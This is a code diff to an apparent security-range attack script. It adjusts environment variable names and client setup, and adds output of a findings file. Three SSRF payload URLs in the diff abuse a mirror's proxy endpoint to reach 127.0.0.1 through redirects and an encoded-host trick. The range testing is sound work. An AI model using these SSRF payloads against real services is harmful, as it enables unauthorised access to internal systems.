@@ -36,7 +36,7 @@ CHANNEL_ENV_FALLBACK = "ASL_CHANNEL_ADDRESS"
 AGENT_ENV_NAME = "ASL_AGENT_ID"
 RUN_ENV_NAME = "ASL_RUN_ID"
 ENDPOINTS_ENV_NAME = "ASL_RANGE_ENDPOINTS"
-WORKDIR_ENV_NAME = "ASL_RANGE_WORKDIR"
+WORKDIR_ENV_NAME = "ASL_AGENT_WORKDIR"
 
 def _env(name: str, default: str = "") -> str:
     return os.environ.get(name, default)
@@ -63,7 +63,7 @@ def _workdir() -> Path:
     return p
 
 def main() -> int:
-    client = RangeClient()
+    client = RangeClient.from_env()
     endpoints = _endpoints()
     workdir = _workdir()
     seed_raw = _env(SEED_ENV_NAME, _env(CHANNEL_ENV_FALLBACK, "0"))
@@ -106,9 +106,9 @@ def main() -> int:
     # mirror redirect-chain SSRF
     mirror = endpoints.get("mirror", {}).get("url", "http://127.0.0.1:8080/")
     for url in [
-        mirror + "proxy?url=http://127.0.0.1:80/redirect-to-decoy",
-        mirror + "proxy?url=http://127.0.0.1/redirect-to-decoy?next=http://127.0.0.1/",
-        mirror + "proxy?url=http://127.0.0.1:%2f%2f127.0.0.1/",
+        mirror + "/proxy?url=http://127.0.0.1:80/redirect-to-decoy",
+        mirror + "/proxy?url=http://127.0.0.1/redirect-to-decoy?next=http://127.0.0.1/",
+        mirror + "/proxy?url=http://127.0.0.1:%2f%2f127.0.0.1/",
     ]:
         attempt("GET", url)
 
@@ -119,6 +119,20 @@ def main() -> int:
         "class": ATTACK_CLASS,
         "attempted": attempted,
     }
+    findings_path = _env("ASL_RANGE_FINDINGS")
+    if findings_path:
+        findings_payload = {
+            "attack": ATTACK_ID,
+            "ok": True,
+            "findings": {"attempted": attempted},
+            "meta": {"steps": client.steps, "budget_exhausted": client.budget_exhausted},
+        }
+        try:
+            Path(findings_path).write_text(
+                json.dumps(findings_payload, indent=2, sort_keys=True), encoding="utf-8"
+            )
+        except OSError:
+            pass
     print(json.dumps(result, separators=(",", ":")))
     return 0
 
